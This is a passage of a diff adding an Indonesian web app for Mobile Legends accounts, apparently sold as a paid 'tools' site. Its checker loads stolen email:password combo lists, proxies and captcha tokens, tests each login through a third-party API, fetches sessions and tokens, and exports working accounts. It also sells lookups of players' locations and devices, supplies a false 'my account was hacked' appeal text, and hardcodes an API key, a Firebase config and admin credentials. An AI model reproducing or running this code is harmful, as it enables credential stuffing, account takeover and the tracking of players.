+                        <p>3. Pengajuan Harian Max 3 Kali</p>
+                    </div>
+                    
+                    <h4 style="color:#ffaa00">TEKS SAKTI BUAT UNPAK</h4>
+                    <div style="background:rgba(255,68,68,0.2);border-left:3px solid #ff4444;padding:10px;border-radius:10px;margin:10px 0">
+                        <p>I'm here to submit an appeal to my account which was hacked because my account was hacked or stolen by someone I don't know and then changed all the login addresses, please Moonton help me.</p>
+                    </div>
+                    
+                    <button class="btn" onclick="copyTutorialText()" style="margin-top:15px">
+                        <i class="fa-regular fa-copy"></i> SALIN TEKS SAKTI
+                    </button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+
+    <script>
+        // ==================== FIREBASE CONFIG ====================
+        const firebaseConfig = {
+            apiKey: "AIzaSyCkWKmK_UmQtk6UEIset5e6iPmFZj0ZLHc",
+            authDomain: "bugemtoolsdb.firebaseapp.com",
+            databaseURL: "https://bugemtoolsdb-default-rtdb.firebaseio.com",
+            projectId: "bugemtoolsdb",
+            storageBucket: "bugemtoolsdb.firebasestorage.app",
+            messagingSenderId: "52270788635",
+            appId: "1:52270788635:web:59bf1c23406beb872e48be",
+            measurementId: "G-SHMYMXM4Z4"
+        };
+
+        // Initialize Firebase
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.database();
+
+        // ==================== BACKGROUND STARS ====================
+        function createStars() {
+            const starsContainer = document.getElementById('stars');
+            for (let i = 0; i < 200; i++) {
+                const star = document.createElement('div');
+                star.className = 'star';
+                const size = Math.random() * 3;
+                star.style.setProperty('--size', `${size}px`);
+                star.style.setProperty('--opacity', Math.random());
+                star.style.setProperty('--duration', `${Math.random() * 3 + 2}s`);
+                star.style.left = `${Math.random() * 100}%`;
+                star.style.top = `${Math.random() * 100}%`;
+                starsContainer.appendChild(star);
+            }
+        }
+        createStars();
+
+        // ==================== FIREBASE DB URL ====================
+        const FIREBASE_DB_URL = 'https://bugemtoolsdb-default-rtdb.firebaseio.com';
+        
+        // ==================== API CONFIG ====================
+        const LOOKUP_BIND_API = 'https://checkton.online/backend/info';
+        const BAN_V2_API = 'https://checkton.online/backend/getBanInfo';
+        const CHECKER_API = 'https://checkton.online/backend/check';
+        const V2L_API = 'https://checkton.online/backend/v2l';
+        const GET_JWT_API = 'https://checkton.online/backend/getJwt';
+        const API_KEY = 'F67z0ITQuy0TTlHjqWq3W9cpuxvlyl5b5dzI2ItDz0M';
+
+        // ==================== ADMIN KHUSUS ====================
+        const ADMIN_USERNAME = 'BABAL';
+        const ADMIN_PASSWORD = '2020';
+
+        // ==================== SETTINGS ====================
+        const MAX_ACCOUNTS = 200;
+        const CHECKER_PRICE = 20000;
+        let SPAM_LIMIT = 5;
+        let SPAM_BLOCK_DURATION = 5;
+        
+        // ==================== 55+ FITUR ====================
+        const FEATURES = [
+            {id:'lookup',name:'LOOKUP',icon:'fa-magnifying-glass',price:6000},
+            {id:'bind',name:'CEK BIND',icon:'fa-link',price:5000},
+            {id:'ban',name:'BAN V1',icon:'fa-ban',price:1500},
+            {id:'ban_v2',name:'BAN V2',icon:'fa-skull',price:1500},
+            {id:'v2l',name:'CEK V2L',icon:'fa-shield',price:1500},
+            {id:'creation_date',name:'CREATION',icon:'fa-calendar',price:5000},
+            {id:'find',name:'FIND',icon:'fa-users',price:1500},
+            {id:'ban_v3',name:'BAN V3',icon:'fa-triangle-exclamation',price:2500},
+            {id:'region',name:'REGION',icon:'fa-map-location-dot',price:1500},
+            {id:'device_log',name:'DEVICE LOG',icon:'fa-mobile-screen',price:1500},
+            {id:'hero_favorite',name:'HERO FAV',icon:'fa-star',price:1500},
+            {id:'level',name:'LEVEL',icon:'fa-level-up',price:1500},
+            {id:'rank',name:'RANK',icon:'fa-trophy',price:1500},
+            {id:'hero_count',name:'HERO COUNT',icon:'fa-users',price:1500},
+            {id:'skin_count',name:'SKIN COUNT',icon:'fa-paint-roller',price:1500},
+            {id:'win_rate',name:'WIN RATE',icon:'fa-chart-line',price:1500},
+            {id:'matches',name:'MATCHES',icon:'fa-gamepad',price:1500},
+            {id:'mvp',name:'MVP',icon:'fa-star',price:1500},
+            {id:'savage',name:'SAVAGE',icon:'fa-skull',price:1500},
+            {id:'maniac',name:'MANIAC',icon:'fa-fire',price:1500},
+            {id:'legendary',name:'LEGENDARY',icon:'fa-crown',price:1500},
+            {id:'kda',name:'KDA',icon:'fa-calculator',price:1500},
+            {id:'team_participation',name:'TEAM FIGHT',icon:'fa-people-group',price:1500},
+            {id:'gold',name:'GOLD',icon:'fa-coins',price:1500},
+            {id:'damage',name:'DAMAGE',icon:'fa-bolt',price:1500},
+            {id:'taken',name:'DAMAGE TAKEN',icon:'fa-shield',price:1500},
+            {id:'most_kills',name:'MOST KILLS',icon:'fa-gun',price:1500},
+            {id:'most_assists',name:'MOST ASSISTS',icon:'fa-handshake',price:1500},
+            {id:'win_streak',name:'WIN STREAK',icon:'fa-arrow-trend-up',price:1500},
+            {id:'last_login',name:'LAST SEEN',icon:'fa-clock',price:1500},
+            {id:'squad',name:'SQUAD',icon:'fa-people-roof',price:1500},
+            {id:'country',name:'NEGARA',icon:'fa-flag',price:1500},
+            {id:'last_country',name:'LAST COUNTRY',icon:'fa-location-dot',price:1500},
+            {id:'locations',name:'LOKASI',icon:'fa-map',price:1500},
+            {id:'devices',name:'DEVICES',icon:'fa-mobile',price:1500},
+            {id:'supreme',name:'SUPREME',icon:'fa-gem',price:1500},
+            {id:'grand',name:'GRAND',icon:'fa-crown',price:1500},
+            {id:'exquisite',name:'EXQUISITE',icon:'fa-star',price:1500},
+            {id:'deluxe',name:'DELUXE',icon:'fa-crown',price:1500},
+            {id:'exceptional',name:'EXCEPTIONAL',icon:'fa-medal',price:1500},
+            {id:'common',name:'COMMON',icon:'fa-shirt',price:1500},
+            {id:'collector_level',name:'COLLECTOR',icon:'fa-layer-group',price:1500},
+            {id:'achievement',name:'ACHIEVEMENT',icon:'fa-medal',price:1500},
+            {id:'credit',name:'CREDIT',icon:'fa-credit-card',price:1500},
+            {id:'starlight',name:'STARLIGHT',icon:'fa-moon',price:1500},
+            {id:'v2l_status',name:'V2L STATUS',icon:'fa-shield-halved',price:1500},
+            {id:'top_heroes',name:'TOP HEROES',icon:'fa-ranking-star',price:1500},
+            {id:'last_match',name:'LAST MATCH',icon:'fa-clock-rotate-left',price:1500},
+            {id:'last_hero',name:'LAST HERO',icon:'fa-user',price:1500},
+            {id:'last_purchase',name:'LAST PURCHASE',icon:'fa-cart-shopping',price:1500},
+            {id:'double_kill',name:'DOUBLE KILL',icon:'fa-2',price:1500},
+            {id:'triple_kill',name:'TRIPLE KILL',icon:'fa-3',price:1500},
+            {id:'hack_location',name:'HACK LOKASI',icon:'fa-location-crosshairs',price:1500},
+            {id:'total_wins',name:'TOTAL WINS',icon:'fa-trophy',price:1500},
+            {id:'mvp_loss',name:'MVP LOSS',icon:'fa-face-frown',price:1500}
+        ];
+
+        let currentUser = null;
+        let currentFeature = null;
+        let v2lType = 'and';
+        let featureStatus = {};
+        let checkHistory = JSON.parse(localStorage.getItem('history') || '[]');
+        let selectedDeposit = 0;
+        let totalUsage = 0;
+
+        // Checker state (DARI INDEX-1.HTML - TANPA CAPMONSTER)
+        let checkerCombo = [];
+        let checkerProxy = [];
+        let captchaTokens = [];
+        let checkerStats = { valid:0, invalid:0, retry:0, gagal:0 };
+        let checkerResults = { valid:[], invalid:[], retry:[], gagal:[] };
+        let checkerActive = false;
+        let selectedWebsiteFile = null;
+        let currentCheckerTab = 'combo';
+
+        // ==================== HELPER ====================
+        function showAlert(msg, type = 'info') {
+            const alert = document.getElementById('alert');
+            const msgSpan = document.getElementById('alertMessage');
+            if (!alert || !msgSpan) return;
+            alert.className = 'alert ' + type;
+            msgSpan.innerHTML = msg;
+            alert.classList.add('show');
+            setTimeout(() => alert.classList.remove('show'), 3000);
+        }
+
+        // ==================== FIREBASE ====================
+        async function firebaseRequest(method, path, data = null) {
+            try {
+                const url = `${FIREBASE_DB_URL}/${path}.json`;
+                const options = { 
+                    method, 
+                    headers: { 'Content-Type': 'application/json' },
+                    mode: 'cors'
+                };
+                if (data) options.body = JSON.stringify(data);
+                
+                const response = await fetch(url, options);
+                if (!response.ok) throw new Error(`HTTP ${response.status}`);
+                return await response.json();
+            } catch(e) {
+                console.error('Firebase error:', e);
+                return null;
+            }
+        }
+
+        // ==================== LOADING ====================
+        function skipLoading() {
+            const loading = document.getElementById('loadingScreen');
+            if (loading) {
+                loading.classList.add('hide');
+                setTimeout(() => loading.style.display = 'none', 500);
+            }
+        }
+        setTimeout(skipLoading, 1500);
+
+        // ==================== LOGIN ====================
+        function switchLoginTab(tab) {
+            const tabLogin = document.getElementById('tabLogin');
+            const tabRegister = document.getElementById('tabRegister');
+            const loginForm = document.getElementById('loginForm');
+            const registerForm = document.getElementById('registerForm');
+            
+            if (tabLogin) tabLogin.classList.toggle('active', tab === 'login');
+            if (tabRegister) tabRegister.classList.toggle('active', tab === 'register');
+            if (loginForm) loginForm.classList.toggle('active', tab === 'login');
+            if (registerForm) registerForm.classList.toggle('active', tab === 'register');
+        }
+
+        async function handleRegister() {
+            const btn = document.getElementById('registerBtn');
+            const u = document.getElementById('registerUsername')?.value.trim() || '';
+            const p = document.getElementById('registerPassword')?.value.trim() || '';
+            const c = document.getElementById('registerConfirm')?.value.trim() || '';
+            
+            if (!u || !p || !c) return showAlert('Semua field harus diisi!', 'error');
+            if (p !== c) return showAlert('Password tidak cocok!', 'error');
+            if (u.length < 3) return showAlert('Username minimal 3 karakter!', 'error');
+            if (p.length < 4) return showAlert('Password minimal 4 karakter!', 'error');
+            
+            if (btn) {
+                btn.disabled = true;
+                btn.innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> REGISTER...';
+            }
+            
+            try {
+                const exist = await firebaseRequest('GET', `users/${u}`);
+                if (exist) {
+                    showAlert('Username sudah digunakan!', 'error');
+                    if (btn) {
+                        btn.disabled = false;
+                        btn.innerHTML = '<i class="fa-solid fa-user-plus"></i> REGISTER';
+                    }
+                    return;
+                }
+                
+                const newUser = {
+                    username: u, 
+                    password: p, 
+                    balance: 0, 
+                    isVIP: false, 
+                    isAdmin: false,
+                    isBlocked: false, 
+                    spamCount: 0, 
+                    lastSpamTime: null, 
+                    blockExpiry: null,
+                    createdAt: new Date().toISOString(),
+                    settings: { 
+                        webName: 'iBallFlyy', 
+                        featureStatus: {} 
+                    }
+                };
+                
+                FEATURES.forEach(f => newUser.settings.featureStatus[f.id] = true);
+                
+                const result = await firebaseRequest('PUT', `users/${u}`, newUser);
+                if (result) {
+                    showAlert('Registrasi berhasil! Silakan login.', 'success');
+                    switchLoginTab('login');
+                } else {
+                    showAlert('Gagal register! Coba lagi.', 'error');
+                }
+            } catch(e) {
+                showAlert('Error: ' + e.message, 'error');
+            } finally {
+                if (btn) {
+                    btn.disabled = false;
+                    btn.innerHTML = '<i class="fa-solid fa-user-plus"></i> REGISTER';
+                }
+            }
+        }
+
+        async function handleLogin() {
+            const btn = document.getElementById('loginBtn');
+            const u = document.getElementById('loginUsername')?.value.trim() || '';
+            const p = document.getElementById('loginPassword')?.value.trim() || '';
+            
+            if (!u || !p) return showAlert('Username dan password harus diisi!', 'error');
+            
+            if (btn) {
+                btn.disabled = true;
+                btn.innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> LOGIN...';
+            }
+            
+            try {
+                // KHUSUS ADMIN: BABAL/2020
+                if (u === ADMIN_USERNAME && p === ADMIN_PASSWORD) {
+                    currentUser = {
+                        username: ADMIN_USERNAME, 
+                        password: ADMIN_PASSWORD, 
+                        balance: 999999999,
+                        isVIP: true, 
+                        isAdmin: true, 
+                        isBlocked: false,
+                        vipExpiry: new Date(2099, 11, 31).toISOString(),
+                        settings: { 
+                            webName: 'iBallFlyy', 
+                            featureStatus: {} 
+                        }
+                    };
+                    FEATURES.forEach(f => currentUser.settings.featureStatus[f.id] = true);
+                    
+                    localStorage.setItem('currentUser', JSON.stringify(currentUser));
+                    loadUserSettings();
+                    
+                    const loginScreen = document.getElementById('loginScreen');
+                    if (loginScreen) loginScreen.classList.add('hide');
+                    
+                    setTimeout(() => {
+                        if (loginScreen) loginScreen.style.display = 'none';
+                        const main = document.getElementById('mainContainer');
+                        const toggle = document.getElementById('sidebarToggle');
+                        if (main) main.style.display = 'block';
+                        if (toggle) toggle.style.display = 'flex';
+                        updateUserInfo();
+                        generateMenuGrid();
+                        loadAdminDashboard();
+                        showAlert('Login admin berhasil!', 'success');
+                    }, 500);
+                    return;
+                }
+
+                // User biasa
+                const user = await firebaseRequest('GET', `users/${u}`);
+                if (!user) {
+                    showAlert('Username tidak ditemukan!', 'error');
+                    if (btn) {
+                        btn.disabled = false;
+                        btn.innerHTML = '<i class="fa-solid fa-right-to-bracket"></i> LOGIN';
+                    }
+                    return;
+                }
+                
+                if (user.password !== p) {
+                    showAlert('Password salah!', 'error');
+                    if (btn) {
+                        btn.disabled = false;
+                        btn.innerHTML = '<i class="fa-solid fa-right-to-bracket"></i> LOGIN';
+                    }
+                    return;
+                }
+                
+                // Pastikan user biasa tidak punya akses admin
+                user.isAdmin = false;
+                
+                // Cek block
+                if (user.isBlocked && user.blockExpiry) {
+                    const now = new Date();
+                    const blockExpiry = new Date(user.blockExpiry);
+                    if (now < blockExpiry) {
+                        const minutes = Math.ceil((blockExpiry - now) / 60000);
+                        showAlert(`Akun diblokir! Sisa: ${minutes} menit`, 'error');
+                        if (btn) {
+                            btn.disabled = false;
+                            btn.innerHTML = '<i class="fa-solid fa-right-to-bracket"></i> LOGIN';
+                        }
+                        return;
+                    } else {
+                        user.isBlocked = false;
+                        user.blockExpiry = null;
+                        user.spamCount = 0;
+                        await firebaseRequest('PUT', `users/${u}`, user);
+                    }
+                }
+
+                currentUser = user;
+                localStorage.setItem('currentUser', JSON.stringify(user));
+                loadUserSettings();
+                
+                const loginScreen = document.getElementById('loginScreen');
+                if (loginScreen) loginScreen.classList.add('hide');
+                
+                setTimeout(() => {
+                    if (loginScreen) loginScreen.style.display = 'none';
+                    const main = document.getElementById('mainContainer');
+                    const toggle = document.getElementById('sidebarToggle');
+                    if (main) main.style.display = 'block';
+                    if (toggle) toggle.style.display = 'flex';
+                    updateUserInfo();
+                    generateMenuGrid();
+                    showAlert('Login berhasil!', 'success');
+                }, 500);
+                
+            } catch(e) {
+                showAlert('Error: ' + e.message, 'error');
+                if (btn) {
+                    btn.disabled = false;
+                    btn.innerHTML = '<i class="fa-solid fa-right-to-bracket"></i> LOGIN';
+                }
+            }
+        }
+
+        function logout() {
+            currentUser = null;
+            localStorage.removeItem('currentUser');
+            
+            const main = document.getElementById('mainContainer');
+            const toggle = document.getElementById('sidebarToggle');
+            const sidebar = document.getElementById('sidebar');
+            const overlay = document.getElementById('sidebarOverlay');
+            const login = document.getElementById('loginScreen');
+            const checker = document.getElementById('checkerPage');
+            const back = document.getElementById('backButton');
+            
+            if (main) main.style.display = 'none';
+            if (toggle) toggle.style.display = 'none';
+            if (sidebar) sidebar.classList.remove('open');
+            if (overlay) overlay.classList.remove('show');
+            if (login) {
+                login.style.display = 'flex';
+                login.classList.remove('hide');
+            }
+            if (checker) checker.classList.remove('active');
+            if (back) back.style.display = 'none';
+            
+            showAlert('Logout berhasil!', 'info');
+        }
+
+        function loadUserSettings() {
+            if (!currentUser?.settings) return;
+            featureStatus = currentUser.settings.featureStatus || {};
+            if (currentUser.settings.webName) {
+                const webTitle = document.getElementById('webTitle');
+                const webSubtitle = document.getElementById('webSubtitle');
+                const loadingLogo = document.getElementById('loadingLogo');
+                const loginWebName = document.getElementById('loginWebName');
+                const webNameInput = document.getElementById('webNameInput');
+                
+                if (webTitle) webTitle.innerHTML = `${currentUser.settings.webName} TOOLS`;
+                if (webSubtitle) webSubtitle.innerHTML = `TOOLS ${currentUser.settings.webName} MLBB`;
+                if (loadingLogo) loadingLogo.innerHTML = currentUser.settings.webName;
+                if (loginWebName) loginWebName.innerHTML = currentUser.settings.webName;
+                if (webNameInput) webNameInput.value = currentUser.settings.webName;
+            }
+        }
+
+        function updateUserInfo() {
+            if (!currentUser) return;
+            
+            const sidebarUsername = document.getElementById('sidebarUsername');
+            const sidebarBalance = document.getElementById('sidebarBalance');
+            const mainBalance = document.getElementById('mainBalance');
+            const sidebarRole = document.getElementById('sidebarRole');
+            const sidebarBadges = document.getElementById('sidebarBadges');
+            const mainBadges = document.getElementById('mainBadges');
+            
+            const bal = `Rp ${(currentUser.balance || 0).toLocaleString()}`;
+            
+            if (sidebarUsername) sidebarUsername.innerHTML = currentUser.username;
+            if (sidebarBalance) sidebarBalance.innerHTML = bal;
+            if (mainBalance) mainBalance.innerHTML = bal;
+            
+            const isVIP = currentUser.isVIP && currentUser.vipExpiry && new Date() < new Date(currentUser.vipExpiry);
+            const isBlocked = currentUser.isBlocked;
+            
+            let badges = '';
+            if (currentUser.isAdmin) {
+                if (sidebarRole) sidebarRole.innerHTML = 'ADMIN';
+                badges = '<span class="admin-badge"><i class="fa-solid fa-shield-halved"></i> ADMIN</span>';
+                
+                // Admin menu (hanya untuk BABAL)
+                const menu = document.getElementById('sidebarMenu');
+                if (menu && !menu.innerHTML.includes('Admin Dashboard')) {
+                    menu.innerHTML = '<li><a href="#" onclick="showAdminDashboard();return false"><i class="fa-solid fa-chart-line"></i> Admin Dashboard</a></li>' + menu.innerHTML;
+                }
+            } else if (isBlocked) {
+                if (sidebarRole) sidebarRole.innerHTML = 'BLOCKED';
+                badges = '<span class="blocked-badge"><i class="fa-solid fa-ban"></i> BLOCKED</span>';
+            } else if (isVIP) {
+                if (sidebarRole) sidebarRole.innerHTML = 'VIP MEMBER';
+                badges = '<span class="vip-badge-sidebar"><i class="fa-solid fa-crown"></i> VIP</span>';
+            } else {
+                if (sidebarRole) sidebarRole.innerHTML = 'MEMBER';
+            }
+            
+            if (sidebarBadges) sidebarBadges.innerHTML = badges;
+            if (mainBadges) mainBadges.innerHTML = badges;
+        }
+
+        async function saveUserToFirebase() {
+            if (!currentUser || currentUser.isAdmin) return;
+            await firebaseRequest('PUT', `users/${currentUser.username}`, currentUser);
+        }
+
+        // ==================== GENERATE MENU ====================
+        function generateMenuGrid() {
+            const menuGrid = document.getElementById('menuGrid');
+            if (!menuGrid) return;
+            
+            let html = '';
+            FEATURES.forEach(f => {
+                const active = featureStatus[f.id] !== false;
+                html += `<div class="menu-card ${active ? '' : 'disabled-feature'}" onclick="selectFeature('${f.id}')" id="menu-${f.id}">
+                    <div class="menu-icon"><i class="fa-solid ${f.icon}"></i></div>
+                    <h3>${f.name}</h3>
+                    <span class="price-badge">Rp${f.price.toLocaleString()}</span>
+                </div>`;
+            });
+            menuGrid.innerHTML = html;
+        }
+
+        function selectFeature(f) {
+            if (!currentUser) return showAlert('Login dulu!', 'error');
+            if (currentUser.isBlocked) return showAlert('Akun diblokir karena spam!', 'error');
+            if (featureStatus[f] === false) return showAlert('Fitur ini dinonaktifkan admin!', 'error');
+            
+            currentFeature = f;
+            document.querySelectorAll('.menu-card').forEach(el => el.classList.remove('active'));
+            const menuCard = document.getElementById(`menu-${f}`);
+            if (menuCard) menuCard.classList.add('active');
+            
+            const feat = FEATURES.find(x => x.id === f);
+            const selectedFeature = document.getElementById('selected-feature');
+            if (selectedFeature) selectedFeature.innerHTML = feat ? feat.name : f.toUpperCase();
+            
+            const price = feat ? feat.price : 1500;
+            const priceInfo = document.getElementById('price-info');
+            if (priceInfo) {
+                priceInfo.innerHTML = (currentUser.isAdmin || (currentUser.isVIP && new Date() < new Date(currentUser.vipExpiry))) ?
+                    '<i class="fa-solid fa-crown" style="color:#ffaa00"></i><span class="price-text">VIP/ADMIN - GRATIS</span>' :
+                    `<i class="fa-solid fa-coins" style="color:#ffaa00"></i><span class="price-text">Harga: <span class="price-value">Rp${price.toLocaleString()}</span></span>`;
+            }
+            
+            const isFind = f === 'find' || f === 'ban_v3';
+            const isSpecial = f === 'ban_v2' || f === 'v2l' || isFind;
+            
+            const standard = document.getElementById('standard-input');
+            const banv2 = document.getElementById('banv2-input');
+            const v2l = document.getElementById('v2l-input');
+            const find = document.getElementById('find-input');
+            
+            if (standard) standard.style.display = isSpecial ? 'none' : 'block';
+            if (banv2) banv2.style.display = f === 'ban_v2' ? 'block' : 'none';
+            if (v2l) v2l.style.display = f === 'v2l' ? 'block' : 'none';
+            if (find) find.style.display = isFind ? 'block' : 'none';
+            
+            const inputSection = document.getElementById('inputSection');
+            if (inputSection) setTimeout(() => inputSection.scrollIntoView({ behavior: 'smooth' }), 100);
+        }
+
+        // ==================== CHECKER (DARI INDEX-1.HTML - TANPA CAPMONSTER) ====================
+        function showCheckerPage() {
+            const checker = document.getElementById('checkerPage');
+            const input = document.getElementById('inputSection');
+            const menu = document.getElementById('menuGrid');
+            const back = document.getElementById('backButton');
+            
+            if (checker) checker.classList.add('active');
+            if (input) input.style.display = 'none';
+            if (menu) menu.style.display = 'none';
+            if (back) back.style.display = 'flex';
+            toggleSidebar();
+        }
+
+        function hideCheckerPage() {
+            const checker = document.getElementById('checkerPage');
+            const input = document.getElementById('inputSection');
+            const menu = document.getElementById('menuGrid');
+            const back = document.getElementById('backButton');
+            
+            if (checker) checker.classList.remove('active');
+            if (input) input.style.display = 'block';
+            if (menu) menu.style.display = 'grid';
+            if (back) back.style.display = 'none';
+        }
+
+        function switchCheckerTab(tab) {
+            currentCheckerTab = tab;
+            document.querySelectorAll('#checkerPage .tab-btn').forEach(b => b.classList.remove('active'));
+            document.querySelectorAll('#checkerPage .tab-content').forEach(c => c.classList.remove('active'));
+            if (event.currentTarget) event.currentTarget.classList.add('active');
+            const tabElement = document.getElementById(`checker-tab-${tab}`);
+            if (tabElement) tabElement.classList.add('active');
+        }
+
+        function handleCheckerFile(input, type) {
+            const file = input.files[0];
+            if (!file) return;
+            
+            const reader = new FileReader();
+            reader.onload = function(e) {
+                const content = e.target.result;
+                const lines = content.split('\n').filter(line => line.trim());
+                
+                if (type === 'combo') {
+                    document.getElementById('checker-combo-paste').value = content;
+                    checkerCombo = lines.filter(line => line.includes(':'));
+                    const info = document.getElementById('checker-combo-info');
+                    info.innerHTML = `<i class="fa-solid fa-check-circle"></i> ${file.name} (${checkerCombo.length} accounts) <i class="fa-solid fa-times remove-file" onclick="removeCheckerFile('combo')"></i>`;
+                    info.classList.add('show');
+                    addCheckerLog(` Loaded ${checkerCombo.length} accounts from ${file.name}`);
+                } else if (type === 'proxy') {
+                    document.getElementById('checker-proxy-paste').value = content;
+                    checkerProxy = lines;
+                    const info = document.getElementById('checker-proxy-info');
+                    info.innerHTML = `<i class="fa-solid fa-check-circle"></i> ${file.name} (${checkerProxy.length} proxies) <i class="fa-solid fa-times remove-file" onclick="removeCheckerFile('proxy')"></i>`;
+                    info.classList.add('show');
+                    addCheckerLog(` Loaded ${checkerProxy.length} proxies from ${file.name}`);
+                }
+            };
+            reader.readAsText(file);
+        }
+
+        function handleCaptchaFile(input) {
+            const file = input.files[0];
+            if (!file) return;
+            
+            const reader = new FileReader();
+            reader.onload = function(e) {
+                const content = e.target.result;
+                const lines = content.split('\n').filter(line => line.trim());
+                captchaTokens = lines;
+                document.getElementById('captcha-paste').value = content;
+                document.getElementById('token-count').textContent = captchaTokens.length;
+                document.getElementById('captcha-log').value = captchaTokens.join('\n');
+                addCheckerLog(` Loaded ${captchaTokens.length} captcha tokens`);
+            };
+            reader.readAsText(file);
+        }
+
+        function removeCheckerFile(type) {
+            if (type === 'combo') {
+                document.getElementById('checker-combo-paste').value = '';
+                document.getElementById('checker-combo-file').value = '';
+                document.getElementById('checker-combo-info').classList.remove('show');
+                checkerCombo = [];
+            } else if (type === 'proxy') {
+                document.getElementById('checker-proxy-paste').value = '';
+                document.getElementById('checker-proxy-file').value = '';
+                document.getElementById('checker-proxy-info').classList.remove('show');
+                checkerProxy = [];
+            }
+        }
+
+        // Captcha
+        window.addEventListener('message', function(e) {
+            if (e.data.type === 'captcha' && e.data.token) {
+                const token = e.data.token;
+                captchaTokens.push(token);
+                document.getElementById('captcha-paste').value = captchaTokens.join('\n');
+                document.getElementById('token-count').textContent = captchaTokens.length;
+                document.getElementById('captcha-log').value = captchaTokens.join('\n');
+                addCheckerLog(` Captcha token received from ${e.data.id}`);
+            }
+        });
+
+        function addCheckerLog(message, type = 'info') {
+            const log = document.getElementById('checker-log');
+            if (!log) return;
+            const entry = document.createElement('div');
+            entry.className = `log-entry ${type}`;
+            const time = new Date().toLocaleTimeString('id-ID', { hour12: false });
+            entry.innerText = `[${time}] ${message}`;
+            log.appendChild(entry);
+            log.scrollTop = log.scrollHeight;
+        }
+
+        function clearCheckerLog() {
+            document.getElementById('checker-log').innerHTML = '';
+            addCheckerLog('Log cleared');
+        }
+
+        function copyCheckerLog() {
+            const log = document.getElementById('checker-log');
+            if (!log) return;
+            navigator.clipboard.writeText(log.innerText);
+            addCheckerLog(' Log copied to clipboard');
+        }
+
+        function updateCheckerStats() {
+            document.getElementById('checker-valid').innerText = checkerStats.valid;
+            document.getElementById('checker-invalid').innerText = checkerStats.invalid;
+            document.getElementById('checker-retry').innerText = checkerStats.retry;
+            document.getElementById('checker-gagal').innerText = checkerStats.gagal;
+            
+            document.getElementById('checker-download-valid').disabled = checkerResults.valid.length === 0;
+            document.getElementById('checker-download-invalid').disabled = checkerResults.invalid.length === 0;
+        }
+
+        // FORMAT ACCOUNT OUTPUT - HANYA DATA REAL, TIDAK ADA CONTOH
+        function formatCheckerAccount(account) {
+            let result = '';
+            
+            // Email:password
+            result += `${account.email}:${account.password}\n`;
+            
+            // ID
+            if (account.role_info && account.role_info.length > 0) {
+                const role = account.role_info[0];
+                if (role.role_id && role.zone_id) {
+                    result += `    ID: ${role.role_id} (${role.zone_id})\n`;
+                }
+            }
+            
+            // GUID
+            if (account.guid) {
+                result += `    GUID: ${account.guid}\n`;
+            }
+            
+            // Data dari lookup
+            if (account.lookup_info && account.lookup_info.length > 0) {
+                const lookup = account.lookup_info[0].data;
+                if (lookup) {
+                    if (lookup.name) result += `    Name: ${lookup.name}\n`;
+                    if (lookup.level) result += `    Level: ${lookup.level}\n`;
+                    if (lookup.current_tier) result += `    Current Tier: ${lookup.current_tier}\n`;
+                    if (lookup.max_tier) result += `    Max Tier: ${lookup.max_tier}\n`;
+                    if (lookup.hero_count) result += `    Hero Count: ${lookup.hero_count}\n`;
+                    if (lookup.skin_count) result += `    Skin Count: ${lookup.skin_count}\n`;
+                    if (lookup.overall_win_rate) result += `    Win Rate: ${lookup.overall_win_rate}\n`;
+                    
+                    // Cek status ban
+                    const lastLogin = lookup.last_login || '';
+                    const match = lastLogin.match(/(\d+)d/);
+                    const daysInactive = match ? parseInt(match[1]) : 0;
+                    const isBanned = daysInactive >= 7;
+                    result += `    Banned: ${isBanned ? 'Yes' : 'No'}\n`;
+                }
+            }
+            
+            // Separator
+            result += `\n------------------------\n\n`;
+            
+            return result;
+        }
+
+        function downloadCheckerFile(type) {
+            let content = '';
+            if (type === 'valid') {
+                content = checkerResults.valid.map(acc => formatCheckerAccount(acc)).join('');
+            } else {
+                content = checkerResults.invalid.map(acc => formatCheckerAccount(acc)).join('');
+            }
+            
+            const blob = new Blob([content], { type: 'text/plain' });
+            const url = URL.createObjectURL(blob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = `${type}_accounts_${Date.now()}.txt`;
+            a.click();
+            URL.revokeObjectURL(url);
+            addCheckerLog(` Downloaded ${type} accounts`);
+        }
+
+        // API Functions dari index-1.html
+        async function checkLogin(email, password, proxy, captcha) {
+            try {
+                const payload = {
+                    login: email,
+                    password: password,
+                    proxy: proxy,
+                    captcha_cn31: captcha,
+                    type: "login"
+                };
+                
+                const response = await fetch(`${CHECKER_API}`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                        'x-api-key': API_KEY
+                    },
+                    body: JSON.stringify(payload)
+                });
+                
+                if (!response.ok) {
+                    return { success: false, error: `HTTP ${response.status}` };
+                }
+                
+                const data = await response.json();
+                
+                if (data.status === 0 && data.data) {
+                    return {
+                        success: true,
+                        guid: data.data.guid,
+                        session: data.data.session,
+                        left_num: data.data.left_num,
+                        name: data.data.name,
+                        full_response: data
+                    };
+                }
+                
+                return { success: false, error: data.message || 'Login failed' };
+                
+            } catch (error) {
+                return { success: false, error: error.message };
+            }
+        }
+
+        async function getJwt(guid, sessionId, proxy) {
+            try {
+                const payload = {
+                    guid: guid,
+                    session_id: sessionId,
+                    proxy: proxy
+                };
+                
+                const response = await fetch(`${GET_JWT_API}`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+                
+                if (!response.ok) return null;
+                
+                const data = await response.json();
+                return data.status === 0 ? data : null;
+                
+            } catch (error) {
+                return null;
+            }
+        }
+
+        async function getV2lInfo(guid, session, reqType = "and") {
+            try {
+                const payload = {
+                    guid: guid,
+                    session: session,
+                    type: reqType
+                };
+                
+                const response = await fetch(`${V2L_API}`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                        'x-api-key': API_KEY
+                    },
+                    body: JSON.stringify(payload)
+                });
+                
+                if (!response.ok) return null;
+                
+                const data = await response.json();
+                return data.status === 0 ? data : null;
+                
+            } catch (error) {
+                return null;
+            }
+        }
+
+        async function getLookupInfo(roleId, zoneId) {
+            try {
+                const payload = {
+                    role_id: String(roleId),
+                    zone_id: String(zoneId),
+                    type: "lookup"
+                };
+                
+                const response = await fetch(`${LOOKUP_BIND_API}`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
